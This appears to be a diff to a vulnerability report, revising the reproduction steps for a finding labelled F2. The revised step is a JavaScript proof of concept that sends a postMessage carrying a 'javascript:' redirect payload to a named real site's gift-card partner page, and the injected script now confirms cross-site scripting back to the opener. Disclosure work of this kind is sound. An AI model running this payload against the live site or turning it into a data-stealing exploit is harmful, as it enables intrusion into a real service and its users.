@@ -21,6 +21,7 @@ Reproduction of F2 without this page:
 
 ```js
 w = window.open("https://www.leboncoin.fr/partners/gift-card-apple");
-// post every ~700ms until the listener registers:
-w.postMessage({redirect:"javascript:document.title='PWNED'"}, "*");
+// post every ~700ms until the listener registers; the payload confirms back:
+w.postMessage({redirect:"javascript:void(window.opener.postMessage('PWNED','*'),document.title='PWNED')"}, "*");
+// your page: addEventListener("message", e => { if (e.data === "PWNED") /* XSS confirmed */ })
 ```
